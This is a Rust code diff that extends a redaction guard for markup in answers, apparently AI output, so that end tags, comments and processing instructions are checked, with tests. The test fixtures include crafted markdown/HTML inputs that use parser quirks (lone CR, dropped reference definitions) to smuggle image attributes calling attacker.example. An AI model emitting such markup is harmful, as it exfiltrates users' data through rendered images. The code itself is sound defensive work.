@@ -336,6 +336,31 @@ impl Leaks {
         while let Some(off) = text[i..].find('<') {
             let start = i + off;
             i = start + 1;
+            // `</div …>`, `<!-- … -->`, `<? … ?>` load nothing on their
+            // own, but after a tag whose `>` a renderer dropped (a
+            // reference definition) the browser reads them as its rest:
+            // their attributes are judged like a tag's.
+            if markup::markup_start(text, start) {
+                match markup::tag(text, start, &mut budget) {
+                    markup::Parse::Done(tag) => {
+                        if !self.tag_allowed(&tag) {
+                            found.push(start..tag.end);
+                        }
+                    }
+                    markup::Parse::Open => {
+                        let closed = format!("{}>", &text[start..]);
+                        let allowed = matches!(
+                            markup::tag(&closed, 0, &mut budget),
+                            markup::Parse::Done(tag) if self.tag_allowed(&tag)
+                        );
+                        if !allowed {
+                            found.push(start..text.len());
+                        }
+                    }
+                    markup::Parse::Unread => found.push(start..start + 2),
+                }
+                continue;
+            }
             if !markup::tag_start(text, start) {
                 continue;
             }
@@ -1371,6 +1396,62 @@ mod tests {
         for text in [
             "<div title=\"a &quot; b\">x</div>",
             "<div\n  class=\"note\">x</div>",
+        ] {
+            assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
+    }
+
+    /// A lone CR ends a line for every renderer: a `>` after it in a block
+    /// quote is taken away like after LF, and the tag may go on.
+    #[test]
+    fn block_quote_markers_after_a_lone_cr_are_seen() {
+        let l = Leaks::new(AnswerGuard::Redact, vec![]);
+        for text in [
+            "> <table title=\"x\"\r> background=https://attacker.example/MARKER>",
+            "> x <table title=\"x\"\r> background=https://attacker.example/MARKER>",
+            "> <img src=/ok.png\r> srcset=\"https://attacker.example/MARKER 1x\">",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            // The rest is text: no tag is left to carry it.
+            assert!(
+                !out.contains("<table") && !out.contains("<img"),
+                "{text:?} -> {out:?}"
+            );
+        }
+        // With LF and CRLF it was already seen.
+        for eol in ["\n", "\r\n"] {
+            let text =
+                format!("> <table title=\"x\"{eol}> background=https://attacker.example/MARKER>");
+            assert_eq!(l.redact(&text, None).1, ["IMAGE"], "{text:?}");
+        }
+    }
+
+    /// A renderer drops a reference definition, and with it the `>` this
+    /// guard reads as a tag's end: the browser reads what comes next
+    /// (`</div …>`, `<!-- … -->`, `<? … ?>`) as the rest of the tag. Its
+    /// attributes are judged like a tag's.
+    #[test]
+    fn end_tags_comments_and_instructions_are_judged() {
+        let l = Leaks::new(AnswerGuard::Redact, vec![]);
+        for text in [
+            "<table x\n\n[d]: <u>\n\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: /u \">\"\n\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: <u>\n</div background=https://attacker.example/MARKER>",
+            "<table x\n\n[d]: <u>\n\n<!-- background=https://attacker.example/MARKER -->",
+            "<table x\n\n[d]: <u>\n\n<? background=https://attacker.example/MARKER ?>",
+            "- <table x\n\n  [d]: <u>\n\n  </div background=https://attacker.example/MARKER>",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            assert!(!out.contains("attacker.example"), "{text:?} -> {out:?}");
+        }
+        // Plain end tags, comments and instructions stay.
+        for text in [
+            "<div>x</div>",
+            "<!-- a note -->",
+            "<?xml version=\"1.0\"?>",
+            "<details><summary>s</summary>x</details>",
         ] {
             assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
         }
